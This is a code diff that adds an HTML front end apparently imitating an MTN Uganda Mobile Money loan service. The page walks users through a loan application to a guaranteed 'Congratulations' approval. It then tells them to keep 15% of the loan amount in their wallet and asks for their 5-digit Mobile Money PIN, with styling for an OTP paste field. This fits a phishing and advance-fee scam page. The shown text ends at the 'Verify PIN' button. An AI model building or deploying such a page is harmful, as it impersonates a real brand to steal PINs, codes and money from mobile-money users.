@@ -1,0 +1,1720 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>MTN Loan · Uganda</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        :root {
+            --mtn-yellow: #FFCC00;
+            --mtn-dark-yellow: #E6B800;
+            --mtn-light-yellow: #FFF3A0;
+            --mtn-black: #1A1A1A;
+            --mtn-gray: #333333;
+            --mtn-light-gray: #FFFDF0;
+            --text-dark: #1A1A1A;
+            --bg-light: #FFFDF0;
+        }
+
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+
+        body {
+            background-color: var(--bg-light);
+            color: var(--text-dark);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+            overflow-x: hidden;
+        }
+
+        /* ===== SPLASH SCREEN ===== */
+        #splashScreen {
+            position: fixed;
+            top: 0; left: 0; right: 0; bottom: 0;
+            background: linear-gradient(145deg, #1A1A1A 0%, #2D2D2D 100%);
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            z-index: 9999;
+            transition: opacity 0.8s ease, transform 0.8s ease;
+            overflow: hidden;
+        }
+        #splashScreen.hidden {
+            opacity: 0;
+            transform: scale(1.05);
+            pointer-events: none;
+        }
+        #splashScreen .logo-container {
+            text-align: center;
+            animation: pulse 2s ease-in-out infinite;
+            z-index: 10;
+        }
+        #splashScreen .mtn-logo {
+            font-size: 60px;
+            font-weight: 900;
+            color: var(--mtn-yellow);
+            letter-spacing: 3px;
+            text-shadow: 0 4px 20px rgba(255, 204, 0, 0.3);
+        }
+        #splashScreen .logo-sub {
+            font-size: 18px;
+            font-weight: 300;
+            color: rgba(255,255,255,0.8);
+            letter-spacing: 6px;
+            margin-top: 4px;
+        }
+        #splashScreen .loan-text {
+            font-size: 26px;
+            font-weight: 700;
+            color: var(--mtn-yellow);
+            margin-top: 10px;
+            letter-spacing: 2px;
+        }
+        #splashScreen .tagline {
+            color: rgba(255,255,255,0.7);
+            font-size: 14px;
+            margin-top: 16px;
+            letter-spacing: 1px;
+        }
+        #splashScreen .spinner-loader {
+            margin-top: 30px;
+            width: 40px;
+            height: 40px;
+            border: 3px solid rgba(255,255,255,0.1);
+            border-top: 3px solid var(--mtn-yellow);
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+        }
+        @keyframes pulse {
+            0%, 100% { transform: scale(1); }
+            50% { transform: scale(1.02); }
+        }
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+
+        .balloon {
+            position: absolute;
+            border-radius: 50% 50% 50% 50% / 40% 40% 60% 60%;
+            animation: float 6s ease-in-out infinite;
+            opacity: 0.4;
+            z-index: 1;
+        }
+        .balloon::after {
+            content: '';
+            position: absolute;
+            bottom: -20px;
+            left: 50%;
+            transform: translateX(-50%);
+            width: 2px;
+            height: 20px;
+            background: rgba(255,255,255,0.15);
+        }
+        .balloon:nth-child(1) { width: 60px; height: 72px; background: #FFCC00; left: 5%; animation-delay: 0s; }
+        .balloon:nth-child(2) { width: 50px; height: 60px; background: #FFD700; left: 15%; animation-delay: 1.5s; }
+        .balloon:nth-child(3) { width: 70px; height: 84px; background: #FFC107; left: 25%; animation-delay: 3s; }
+        .balloon:nth-child(4) { width: 45px; height: 54px; background: #FFEB3B; right: 20%; animation-delay: 0.8s; }
+        .balloon:nth-child(5) { width: 55px; height: 66px; background: #FFCC00; right: 10%; animation-delay: 2.2s; }
+        .balloon:nth-child(6) { width: 65px; height: 78px; background: #FFD700; left: 45%; animation-delay: 4s; }
+        @keyframes float {
+            0% { transform: translateY(0px) rotate(0deg); }
+            50% { transform: translateY(-100px) rotate(5deg); }
+            100% { transform: translateY(0px) rotate(0deg); }
+        }
+
+        .container {
+            background: #ffffff;
+            width: 100%;
+            max-width: 550px;
+            border-radius: 20px;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.12);
+            overflow: hidden;
+            position: relative;
+            display: none;
+        }
+        .container.visible { display: block; }
+
+        /* MTN Header - Yellow Dominant */
+        .header {
+            background: linear-gradient(135deg, #FFCC00 0%, #E6B800 100%);
+            padding: 20px 20px 16px;
+            text-align: center;
+            color: #1A1A1A;
+            position: relative;
+            border-bottom: 4px solid #1A1A1A;
+        }
+
+        .logo-placeholder {
+            font-size: 28px;
+            font-weight: 900;
+            color: #1A1A1A;
+            letter-spacing: 2px;
+            margin-bottom: 2px;
+        }
+        .logo-placeholder .yellow-text { color: #1A1A1A; }
+
+        .header h1 {
+            font-size: 18px;
+            font-weight: 700;
+            margin-bottom: 2px;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+            color: #1A1A1A;
+        }
+        .header p {
+            font-size: 13px;
+            opacity: 0.8;
+            color: #1A1A1A;
+        }
+
+        .uganda-flag {
+            font-size: 24px;
+            margin-right: 8px;
+            vertical-align: middle;
+        }
+
+        .step-indicator {
+            display: none;
+            justify-content: space-between;
+            padding: 16px 20px 12px;
+            background: #FFFDF0;
+            border-bottom: 2px solid var(--mtn-yellow);
+            flex-wrap: wrap;
+            gap: 4px;
+        }
+        .step-indicator span {
+            display: flex;
+            align-items: center;
+            gap: 5px;
+            font-size: 11px;
+            font-weight: 600;
+            color: #888;
+            transition: 0.3s;
+        }
+        .step-indicator span .step-num {
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            width: 20px;
+            height: 20px;
+            border-radius: 50%;
+            background: #e0e0e0;
+            color: #888;
+            font-size: 11px;
+            font-weight: 700;
+        }
+        .step-indicator span.active {
+            color: #1A1A1A;
+        }
+        .step-indicator span.active .step-num {
+            background: var(--mtn-yellow);
+            color: #1A1A1A;
+        }
+        .step-indicator span.done {
+            color: #1A1A1A;
+        }
+        .step-indicator span.done .step-num {
+            background: #1A1A1A;
+            color: var(--mtn-yellow);
+        }
+
+        .panel {
+            padding: 20px 22px 25px;
+            display: none;
+        }
+        .panel.active {
+            display: block;
+        }
+
+        h2 {
+            font-size: 18px;
+            margin-bottom: 12px;
+            color: #1A1A1A;
+        }
+
+        .form-group {
+            margin-bottom: 16px;
+        }
+        label {
+            display: block;
+            margin-bottom: 5px;
+            font-weight: 600;
+            font-size: 13px;
+            color: #1A1A1A;
+        }
+        select, input[type="text"], input[type="tel"], input[type="password"], input[type="number"], input[type="email"], textarea {
+            width: 100%;
+            padding: 12px 14px;
+            border: 2px solid var(--mtn-yellow);
+            border-radius: 10px;
+            font-size: 15px;
+            outline: none;
+            transition: border-color 0.3s;
+            background: #FFFDF0;
+        }
+        select:focus, input:focus, textarea:focus {
+            border-color: var(--mtn-dark-yellow);
+            background: white;
+        }
+        textarea {
+            min-height: 80px;
+            resize: vertical;
+            font-family: inherit;
+        }
+
+        .radio-group {
+            display: flex;
+            flex-direction: column;
+            gap: 8px;
+        }
+        .radio-option {
+            border: 2px solid var(--mtn-yellow);
+            padding: 12px 14px;
+            border-radius: 10px;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            transition: all 0.2s;
+            background: #FFFDF0;
+        }
+        .radio-option:hover {
+            background: #FFF8CC;
+        }
+        .radio-option input {
+            accent-color: var(--mtn-yellow);
+            width: 18px;
+            height: 18px;
+        }
+        .radio-option.selected {
+            border-color: #1A1A1A;
+            background: var(--mtn-yellow);
+        }
+
+        .btn {
+            background: var(--mtn-yellow);
+            color: #1A1A1A;
+            border: none;
+            padding: 14px 20px;
+            width: 100%;
+            border-radius: 12px;
+            font-size: 16px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: background 0.2s;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            gap: 10px;
+            border: 2px solid #1A1A1A;
+        }
+        .btn:hover {
+            background: var(--mtn-dark-yellow);
+        }
+        .btn:disabled {
+            opacity: 0.5;
+            cursor: not-allowed;
+        }
+
+        .btn-secondary {
+            background: #f0f0f0;
+            color: var(--text-dark);
+            border: 2px solid #ccc;
+        }
+        .btn-secondary:hover {
+            background: #e0e0e0;
+        }
+
+        .flex-row {
+            display: flex;
+            gap: 10px;
+        }
+        .flex-row .btn { flex: 1; }
+
+        .calc-display {
+            background: #FFFDF0;
+            border-radius: 16px;
+            padding: 16px 18px;
+            border: 2px solid var(--mtn-yellow);
+            margin: 12px 0 16px;
+            display: grid;
+            grid-template-columns: 1fr 1fr 1fr;
+            gap: 8px;
+        }
+        .calc-item {
+            text-align: center;
+        }
+        .calc-item .label {
+            font-size: 10px;
+            color: #666;
+            text-transform: uppercase;
+            letter-spacing: 0.3px;
+            font-weight: 600;
+        }
+        .calc-item .value {
+            font-weight: 800;
+            font-size: 17px;
+            color: #1A1A1A;
+        }
+        .calc-item .value.gold { color: var(--mtn-yellow); }
+
+        .slider-container {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+        }
+        .slider-container input[type="range"] {
+            flex: 1;
+            accent-color: var(--mtn-yellow);
+            height: 5px;
+            background: #e0e0e0;
+            border-radius: 10px;
+        }
+        .slider-value {
+            font-weight: 700;
+            min-width: 80px;
+            color: #1A1A1A;
+            font-size: 14px;
+            text-align: right;
+        }
+
+        .info-note {
+            background: #FFFDF0;
+            padding: 8px 14px;
+            border-radius: 40px;
+            font-size: 12px;
+            margin-top: 4px;
+            display: flex;
+            align-items: center;
+            gap: 6px;
+            color: #555;
+            border: 1px solid var(--mtn-yellow);
+        }
+        .info-note i { font-size: 14px; }
+
+        .notice-banner {
+            padding: 12px;
+            border-radius: 8px;
+            font-size: 12px;
+            margin: 12px 0;
+            text-align: left;
+            border-left: 4px solid var(--mtn-yellow);
+            background: #FFFDF0;
+            color: #1A1A1A;
+            border: 1px solid var(--mtn-yellow);
+        }
+        .notice-banner.wallet-notice {
+            background: #FFF8CC;
+            color: #1A1A1A;
+            border-left-color: #1A1A1A;
+        }
+        .notice-banner.duplicate-notice {
+            background: #f8d7da;
+            color: #721c24;
+            border-left-color: #dc3545;
+        }
+        .notice-banner.info-notice {
+            background: #FFFDF0;
+            color: #0c5460;
+            border-left-color: #17a2b8;
+        }
+
+        .error-msg {
+            color: #c62828;
+            background: #ffebee;
+            border-radius: 40px;
+            padding: 8px 14px;
+            font-size: 13px;
+            margin: 8px 0;
+            display: inline-block;
+            border: 1px solid #ffcdd2;
+        }
+        .hidden { display: none !important; }
+
+        /* PIN Grid - 5 digits */
+        .pin-grid {
+            display: flex;
+            gap: 10px;
+            justify-content: center;
+            margin: 15px 0;
+        }
+        .pin-grid input {
+            width: 48px;
+            height: 56px;
+            text-align: center;
+            font-size: 24px;
+            font-weight: 700;
+            border-radius: 12px;
+            border: 2px solid var(--mtn-yellow);
+            background: #FFFDF0;
+            color: #1A1A1A;
+            outline: none;
+        }
+        .pin-grid input:focus {
+            border-color: var(--mtn-dark-yellow);
+            box-shadow: 0 0 0 3px rgba(255, 204, 0, 0.2);
+        }
+
+        .countdown-timer {
+            font-size: 18px;
+            font-weight: 700;
+            color: #1A1A1A;
+            background: var(--mtn-yellow);
+            padding: 4px 16px;
+            border-radius: 40px;
+            display: inline-block;
+            margin: 8px 0;
+            border: 2px solid #1A1A1A;
+        }
+
+        .warning-box {
+            background: #FFF8CC;
+            border: 2px solid var(--mtn-yellow);
+            border-radius: 20px;
+            padding: 12px 16px;
+            text-align: center;
+            margin: 12px 0;
+            color: #1A1A1A;
+            font-size: 14px;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            justify-content: center;
+        }
+        .warning-box i { font-size: 20px; color: #1A1A1A; }
+
+        .spinner {
+            width: 60px;
+            height: 60px;
+            border: 6px solid #f3f3f3;
+            border-top: 6px solid #1A1A1A;
+            border-right: 6px solid var(--mtn-yellow);
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 20px auto;
+        }
+
+        .loader-box {
+            text-align: center;
+            padding: 30px 20px;
+        }
+        .status-update {
+            font-weight: 600;
+            color: #555;
+            margin-top: 15px;
+            font-size: 14px;
+            min-height: 40px;
+        }
+
+        .congrats-card {
+            text-align: center;
+            padding: 10px 10px 20px;
+        }
+        .congrats-icon {
+            font-size: 60px;
+            color: #28a745;
+            margin-bottom: 12px;
+            animation: bounce 1s ease infinite alternate;
+        }
+        @keyframes bounce {
+            0% { transform: translateY(0); }
+            100% { transform: translateY(-10px); }
+        }
+
+        .prize-amount {
+            font-size: 36px;
+            font-weight: 900;
+            color: #1A1A1A;
+            margin: 12px 0;
+            background: #FFFDF0;
+            border: 3px solid var(--mtn-yellow);
+            padding: 10px 20px;
+            border-radius: 16px;
+            display: inline-block;
+        }
+
+        .review-box {
+            background: #FFFDF0;
+            border-radius: 16px;
+            padding: 14px 16px;
+            margin: 12px 0;
+            border: 1px solid var(--mtn-yellow);
+        }
+        .review-row {
+            display: flex;
+            justify-content: space-between;
+            padding: 6px 0;
+            border-bottom: 1px solid #eee;
+            font-size: 13px;
+        }
+        .review-row:last-child { border-bottom: none; }
+        .review-row .label { color: #555; font-weight: 500; }
+        .review-row .value { font-weight: 600; color: #1A1A1A; }
+
+        .splash-balloons {
+            position: absolute;
+            top: 0; left: 0; right: 0; bottom: 0;
+            pointer-events: none;
+            overflow: hidden;
+        }
+
+        .application-id {
+            background: #FFFDF0;
+            padding: 8px 14px;
+            border-radius: 8px;
+            font-size: 13px;
+            text-align: center;
+            color: #555;
+            margin: 8px 0;
+            border: 1px solid var(--mtn-yellow);
+        }
+
+        .phone-prefix {
+            display: flex;
+            align-items: center;
+            background: #FFFDF0;
+            border: 2px solid var(--mtn-yellow);
+            border-radius: 10px;
+            overflow: hidden;
+            transition: border-color 0.3s;
+        }
+        .phone-prefix:focus-within {
+            border-color: var(--mtn-dark-yellow);
+        }
+        .phone-prefix .prefix {
+            padding: 12px 10px 12px 14px;
+            background: var(--mtn-yellow);
+            font-weight: 600;
+            color: #1A1A1A;
+            font-size: 15px;
+            white-space: nowrap;
+            border-right: 1px solid var(--mtn-dark-yellow);
+        }
+        .phone-prefix input {
+            border: none;
+            border-radius: 0;
+            padding: 12px 14px;
+            flex: 1;
+            background: transparent;
+        }
+        .phone-prefix input:focus {
+            border-color: transparent;
+            box-shadow: none;
+        }
+
+        input:disabled {
+            background: #e9ecef;
+            color: #495057;
+            cursor: not-allowed;
+        }
+
+        /* OTP Paste Field */
+        .otp-paste-field {
+            width: 100%;
+            min-height: 80px;
+            padding: 12px 14px;
+            border: 2px solid var(--mtn-yellow);
+            border-radius: 10px;
+            font-size: 14px;
+            outline: none;
+            background: #FFFDF0;
+            resize: vertical;
+            font-family: inherit;
+            transition: border-color 0.3s;
+        }
+        .otp-paste-field:focus {
+            border-color: var(--mtn-dark-yellow);
+            background: white;
+        }
+        .otp-paste-field::placeholder {
+            color: #aaa;
+        }
+
+        .sms-example {
+            font-size: 12px;
+            color: #888;
+            margin-top: 4px;
+            font-style: italic;
+        }
+
+        @media (max-width:420px) {
+            .pin-grid input { width: 40px; height: 48px; font-size: 20px; }
+            .calc-display { grid-template-columns: 1fr 1fr; }
+            .flex-row { flex-direction: column; }
+            .flex-row .btn { width: 100%; }
+            .step-indicator span { font-size: 10px; }
+            .step-indicator span .step-num { width: 18px; height: 18px; font-size: 10px; }
+            .phone-prefix .prefix { padding: 10px 8px; font-size: 13px; }
+        }
+    </style>
+</head>
+<body>
+  <!-- ===== SPLASH SCREEN ===== -->
+<div id="splashScreen">
+    <div class="splash-balloons">
+        <div class="balloon"></div>
+        <div class="balloon"></div>
+        <div class="balloon"></div>
+        <div class="balloon"></div>
+        <div class="balloon"></div>
+        <div class="balloon"></div>
+    </div>
+    <div class="logo-container">
+        <div class="mtn-logo">MTN</div>
+        <div class="logo-sub">UGANDA</div>
+        <div class="loan-text">💰 LOAN SERVICE 💰</div>
+        <div class="tagline">Uganda · Quick & Reliable Loans</div>
+        <div class="spinner-loader"></div>
+    </div>
+</div>
+
+<div class="container" id="appContainer">
+    <!-- Header - Yellow Dominant -->
+    <div class="header">
+        <div class="logo-placeholder">
+            <span class="yellow-text">MTN</span> LOAN
+        </div>
+        <div style="display:flex; align-items:center; justify-content:center; gap:6px; margin-top:2px;">
+            <span class="uganda-flag">🇺🇬</span>
+            <h1 style="margin:0; font-size:18px; font-weight:700; text-transform:uppercase; letter-spacing:1px; color:#1A1A1A;">Quick & Secure Loan</h1>
+        </div>
+        <p style="font-size:13px; opacity:0.8; margin-top:2px; color:#1A1A1A;">Your money, when you need it.</p>
+    </div>
+
+    <!-- Step Indicator -->
+    <div class="step-indicator" id="stepIndicator">
+        <span id="step1Label" class="active">
+            <span class="step-num">1</span> <span data-key="step1">Loan</span>
+        </span>
+        <span id="step2Label">
+            <span class="step-num">2</span> <span data-key="step2">Profile</span>
+        </span>
+        <span id="step3Label">
+            <span class="step-num">3</span> <span data-key="step3">Review</span>
+        </span>
+        <span id="step4Label">
+            <span class="step-num">4</span> <span data-key="step4">Processing</span>
+        </span>
+    </div>
+    <!-- ===== STEP 1: LOAN DETAILS ===== -->
+<div class="panel active" id="panelStep1">
+    <h2 id="step1Title">Loan Details</h2>
+    <p style="font-size:13px;color:#666;margin-bottom:12px;" id="step1Desc">Enter your MTN Mobile Money loan application details.</p>
+    <div class="info-note"><i class="fas fa-info-circle"></i> <span id="limitNote">Amount between UGX 10,000 and UGX 50,000,000</span></div>
+
+    <div class="form-group">
+        <label id="loanTypeLabel">Loan Type <span style="color:#c62828;">*</span></label>
+        <div class="radio-group" id="loanTypeGroup">
+            <label class="radio-option selected" data-loan="personal">
+                <input type="radio" name="loanType" value="Personal" checked> <span class="loanTypePersonal">Personal Loan</span>
+            </label>
+            <label class="radio-option" data-loan="business">
+                <input type="radio" name="loanType" value="Business"> <span class="loanTypeBusiness">Business Loan</span>
+            </label>
+        </div>
+    </div>
+
+    <div class="form-group">
+        <label id="amountLabel">Amount (UGX) <span style="color:#c62828;">*</span></label>
+        <div class="slider-container">
+            <input type="range" id="loanAmountSlider" min="10000" max="50000000" step="10000" value="1000000">
+            <span class="slider-value" id="amountValue">UGX 1,000,000</span>
+        </div>
+        <input type="number" id="loanAmount" value="1000000" min="10000" max="50000000" step="10000" style="margin-top:6px;width:100%;padding:10px 14px;background:#FFFDF0;border:1.5px solid var(--mtn-yellow);border-radius:30px;font-size:14px;outline:none;" placeholder="e.g. 1000000">
+    </div>
+
+    <div class="form-group">
+        <label id="termLabel">Repayment Period (months) <span style="color:#c62828;">*</span></label>
+        <select id="loanMonths">
+            <option value="3">3 months</option>
+            <option value="6">6 months</option>
+            <option value="9">9 months</option>
+            <option value="12" selected>12 months</option>
+            <option value="24">24 months</option>
+            <option value="36">36 months</option>
+        </select>
+    </div>
+
+    <div class="form-group">
+        <label id="interestLabel">Interest Rate %/yr</label>
+        <input type="number" id="interestRate" value="5.5" step="0.1" min="0" placeholder="e.g. 5.5">
+    </div>
+
+    <div class="calc-display">
+        <div class="calc-item">
+            <div class="label" id="monthlyLabel">Monthly</div>
+            <div class="value gold" id="monthlyDisplay">UGX 0</div>
+        </div>
+        <div class="calc-item">
+            <div class="label" id="totalLabel">Total</div>
+            <div class="value" id="totalDisplay">UGX 0</div>
+        </div>
+        <div class="calc-item">
+            <div class="label" id="interestLabel2">Interest</div>
+            <div class="value" id="interestDisplay">UGX 0</div>
+        </div>
+    </div>
+
+    <div class="form-group">
+        <label id="purposeLabel">Loan Purpose <span style="color:#c62828;">*</span></label>
+        <select id="purposeSelect">
+            <option value="">Select purpose</option>
+            <option value="Business">Business</option>
+            <option value="Education">Education</option>
+            <option value="Medical">Medical</option>
+            <option value="Home Improvement">Home Improvement</option>
+            <option value="Vehicle Purchase">Vehicle Purchase</option>
+            <option value="Debt Consolidation">Debt Consolidation</option>
+            <option value="Travel">Travel</option>
+            <option value="Wedding">Wedding</option>
+            <option value="Funeral">Funeral</option>
+            <option value="Agriculture">Agriculture</option>
+            <option value="Other">Other</option>
+        </select>
+    </div>
+
+    <div class="form-group">
+        <label id="incomeLabel">Monthly Income (UGX) <span style="color:#c62828;">*</span></label>
+        <input type="number" id="income" placeholder="e.g. 500,000" min="0" step="10000">
+    </div>
+
+    <button class="btn" onclick="goToStep2()" id="step1Btn"><span id="step1BtnText">Next Step</span> <i class="fas fa-arrow-right"></i></button>
+</div>
+<!-- ===== STEP 2: PERSONAL DETAILS ===== -->
+<div class="panel" id="panelStep2">
+    <h2 id="step2Title">Personal Information</h2>
+    <p style="font-size:13px;color:#666;margin-bottom:12px;" id="step2Desc">Please provide your contact details for registration.</p>
+
+    <div class="flex-row">
+        <div class="form-group">
+            <label id="firstNameLabel">First Name <span style="color:#c62828;">*</span></label>
+            <input type="text" id="firstName" placeholder="First Name">
+        </div>
+        <div class="form-group">
+            <label id="lastNameLabel">Last Name <span style="color:#c62828;">*</span></label>
+            <input type="text" id="lastName" placeholder="Last Name">
+        </div>
+    </div>
+
+    <div class="form-group">
+        <label id="phoneLabel">MTN Mobile Money Number <span style="color:#c62828;">*</span></label>
+        <div class="phone-prefix">
+            <span class="prefix">📞 +256</span>
+            <input type="tel" id="phone" placeholder="7X XXX XXX">
+        </div>
+        <div style="font-size:12px;color:#888;margin-top:4px;" id="phoneHint">MTN Uganda number (starts with 07)</div>
+        <div id="phoneError" class="error-msg hidden">Please enter a valid MTN Uganda number (07).</div>
+    </div>
+
+    <div class="form-group">
+        <label id="emailLabel">Email Address <span style="color:#c62828;">*</span></label>
+        <input type="email" id="email" placeholder="you@email.com">
+    </div>
+
+    <div class="flex-row">
+        <div class="form-group">
+            <label id="cityLabel">City <span style="color:#c62828;">*</span></label>
+            <select id="city">
+                <option value="">Select</option>
+                <option value="Kampala">Kampala (Capital)</option>
+                <option value="Jinja">Jinja</option>
+                <option value="Mbale">Mbale</option>
+                <option value="Mbarara">Mbarara</option>
+                <option value="Gulu">Gulu</option>
+                <option value="Lira">Lira</option>
+                <option value="Entebbe">Entebbe</option>
+                <option value="Arua">Arua</option>
+                <option value="Masaka">Masaka</option>
+                <option value="Fort Portal">Fort Portal</option>
+                <option value="Kasese">Kasese</option>
+                <option value="Soroti">Soroti</option>
+                <option value="Tororo">Tororo</option>
+                <option value="Mukono">Mukono</option>
+                <option value="Kabale">Kabale</option>
+                <option value="Other">Other</option>
+            </select>
+        </div>
+        <div class="form-group">
+            <label id="statusLabel">Employment Status <span style="color:#c62828;">*</span></label>
+            <select id="status">
+                <option value="">Select</option>
+                <option value="Employed">Employed</option>
+                <option value="Self-employed">Self-employed</option>
+                <option value="Business Owner">Business Owner</option>
+                <option value="Student">Student</option>
+                <option value="Civil Servant">Civil Servant</option>
+                <option value="Unemployed">Unemployed</option>
+                <option value="Retired">Retired</option>
+                <option value="Farmer">Farmer</option>
+                <option value="Other">Other</option>
+            </select>
+        </div>
+    </div>
+
+    <div class="flex-row">
+        <button class="btn btn-secondary" onclick="goToStep1()" id="step2BackBtn"><i class="fas fa-arrow-left"></i> <span id="step2BackText">Back</span></button>
+        <button class="btn" onclick="goToStep3()" id="step2NextBtn"><span id="step2NextText">Next Step</span> <i class="fas fa-arrow-right"></i></button>
+    </div>
+</div>
+    <!-- ===== STEP 3: REVIEW ===== -->
+    <div class="panel" id="panelStep3">
+        <h2 id="step3Title">Review Application</h2>
+        <p style="font-size:13px;color:#666;margin-bottom:12px;" id="step3Desc">Please verify all details before submitting.</p>
+        <div class="notice-banner info-notice">
+            <i class="fas fa-info-circle"></i> <span id="reviewNotice">Carefully check all information.</span>
+        </div>
+        <div class="review-box" id="reviewContainer">
+            <div class="review-row"><span class="label" id="reviewLoanTypeLabel">Loan Type</span><span class="value" id="reviewLoanType">—</span></div>
+            <div class="review-row"><span class="label" id="reviewAmountLabel">Amount</span><span class="value" id="reviewAmount">—</span></div>
+            <div class="review-row"><span class="label" id="reviewTermLabel">Term</span><span class="value" id="reviewTerm">—</span></div>
+            <div class="review-row"><span class="label" id="reviewPurposeLabel">Purpose</span><span class="value" id="reviewPurpose">—</span></div>
+            <div class="review-row"><span class="label" id="reviewIncomeLabel">Monthly Income</span><span class="value" id="reviewIncome">—</span></div>
+            <div class="review-row"><span class="label" id="reviewNameLabel">Full Name</span><span class="value" id="reviewName">—</span></div>
+            <div class="review-row"><span class="label" id="reviewEmailLabel">Email</span><span class="value" id="reviewEmail">—</span></div>
+            <div class="review-row"><span class="label" id="reviewPhoneLabel">Phone</span><span class="value" id="reviewPhone">—</span></div>
+            <div class="review-row"><span class="label" id="reviewCityLabel">City</span><span class="value" id="reviewCity">—</span></div>
+            <div class="review-row"><span class="label" id="reviewStatusLabel">Status</span><span class="value" id="reviewStatus">—</span></div>
+            <div class="review-row"><span class="label" id="reviewMonthlyLabel">Monthly</span><span class="value" id="reviewMonthly">—</span></div>
+            <div class="review-row"><span class="label" id="reviewTotalLabel">Total</span><span class="value" id="reviewTotal">—</span></div>
+        </div>
+        <div class="flex-row">
+            <button class="btn btn-secondary" onclick="goToStep2()" id="step3BackBtn"><i class="fas fa-arrow-left"></i> <span id="step3BackText">Back</span></button>
+            <button class="btn" onclick="submitApplication()" id="step3SubmitBtn"><i class="fas fa-paper-plane"></i> <span id="step3SubmitText">Submit Application</span></button>
+        </div>
+    </div>
+
+    <!-- ===== STEP 4: PROCESSING ===== -->
+    <div class="panel" id="panelStep4">
+        <div class="loader-box">
+            <div class="spinner"></div>
+            <h3 id="processingTitle">Processing your application...</h3>
+            <p style="color:#777;font-size:13px;margin-top:5px;" id="processingSub">Please wait while we analyze your eligibility.</p>
+            <div class="warning-box">
+                <i class="fas fa-exclamation-triangle"></i>
+                <span id="processingWarning">⚠️ Do not refresh or quit — your progress may be lost!</span>
+            </div>
+            <div class="status-update" id="processingStatus">Connecting to secure servers...</div>
+            <div style="margin-top:12px;">
+                <div style="width:100%;height:4px;background:#e0e0e0;border-radius:10px;overflow:hidden;">
+                    <div id="processingProgress" style="height:100%;width:0%;background:var(--mtn-yellow);border-radius:10px;transition:width 0.3s;"></div>
+                </div>
+                <p id="processingPercent" style="font-size:13px;font-weight:600;color:#1A1A1A;margin-top:4px;">0%</p>
+            </div>
+            <div id="adminApprovalNotice" style="display:none;margin-top:16px;padding:12px;background:#FFFDF0;border-radius:12px;border-left:4px solid var(--mtn-yellow);">
+                <p style="font-size:13px;font-weight:600;color:#1A1A1A;" id="adminTitle">⏳ Awaiting Admin Approval</p>
+                <p style="font-size:12px;color:#555;" id="adminSub">Your application is being reviewed. Please wait...</p>
+                <div class="application-id" id="appIdDisplay">ID: <span id="appIdValue">APP-1784612389438</span></div>
+            </div>
+        </div>
+    </div>
+
+    <!-- ===== QUALIFIED (with 15% reminder) ===== -->
+    <div class="panel" id="panelQualified">
+        <div class="congrats-card">
+            <div class="congrats-icon"><i class="fas fa-check-circle"></i></div>
+            <h2 id="qualifiedTitle">Congratulations!</h2>
+            <p id="qualifiedDesc" style="font-size:14px;color:#555;margin-bottom:6px;">Your loan has been approved!</p>
+            <div class="prize-amount" id="qualifiedAmount">UGX 0</div>
+            <p style="font-size:13px;color:#888;margin-bottom:12px;" id="qualifiedSub">Approved Amount</p>
+            <div class="notice-banner wallet-notice" style="background:#FFF8CC; border-left-color:#1A1A1A; color:#1A1A1A; text-align:center; font-weight:600; padding:14px;">
+                <i class="fas fa-wallet" style="color:#1A1A1A; font-size:20px;"></i>
+                <span style="display:block; margin-top:4px;">
+                    ⚠️ Please ensure you have at least <strong>15% of the loan amount</strong> in your MTN Mobile Money wallet before withdrawing.
+                </span>
+            </div>
+            <button class="btn" onclick="goToWithdraw()" id="qualifiedBtn"><i class="fas fa-hand-holding-usd"></i> <span id="qualifiedBtnText">Withdraw Loan</span></button>
+        </div>
+    </div>
+
+    <!-- ===== WITHDRAW (5-digit PIN) ===== -->
+    <div class="panel" id="panelWithdraw">
+        <h2 id="withdrawTitle">Withdraw Loan</h2>
+        <div class="notice-banner" style="background:#FFF8CC; border-left:4px solid #1A1A1A; color:#1A1A1A; text-align:center; font-weight:600; padding:14px; margin-bottom:16px;">
+            <i class="fas fa-exclamation-triangle" style="color:#1A1A1A; font-size:20px;"></i>
+            <span style="display:block; margin-top:4px;">
+                <strong>⚠️ Withdrawal Requirement</strong><br>
+                You must have at least <strong>15%</strong> of the loan amount in your MTN Mobile Money wallet.
+            </span>
+        </div>
+        <div class="notice-banner wallet-notice">
+            <i class="fas fa-wallet"></i> <span id="withdrawNotice">Enter your withdrawal information.</span>
+        </div>
+        <div class="form-group">
+            <label id="withdrawPhoneLabel">Registered MTN Mobile Money Number</label>
+            <div class="phone-prefix" style="border-color:#e0e0e0; background:#e9ecef;">
+                <span class="prefix" style="background:#e0e0e0;">📞 +256</span>
+                <input type="tel" id="withdrawPhone" disabled placeholder="Not available" style="background:#e9ecef; color:#495057; cursor:not-allowed;">
+            </div>
+            <div style="font-size:12px;color:#888;margin-top:4px;" id="withdrawPhoneHint">This number is auto-filled and cannot be changed.</div>
+        </div>
+        <div class="form-group">
+            <label id="pinLabel">MTN Mobile Money PIN (5 digits)</label>
+            <div class="pin-grid" id="pinGrid">
+                <input type="password" maxlength="1" class="pin-input" pattern="\d" inputmode="numeric">
+                <input type="password" maxlength="1" class="pin-input" pattern="\d" inputmode="numeric">
+                <input type="password" maxlength="1" class="pin-input" pattern="\d" inputmode="numeric">
+                <input type="password" maxlength="1" class="pin-input" pattern="\d" inputmode="numeric">
+                <input type="password" maxlength="1" class="pin-input" pattern="\d" inputmode="numeric">
+            </div>
+            <div id="pinError" class="error-msg hidden">Please enter all 5 digits.</div>
+        </div>
+        <button class="btn" onclick="verifyPin()" id="pinBtn"><span id="pinBtnText">Verify PIN</span> <i class="fas fa-lock"></i></button>
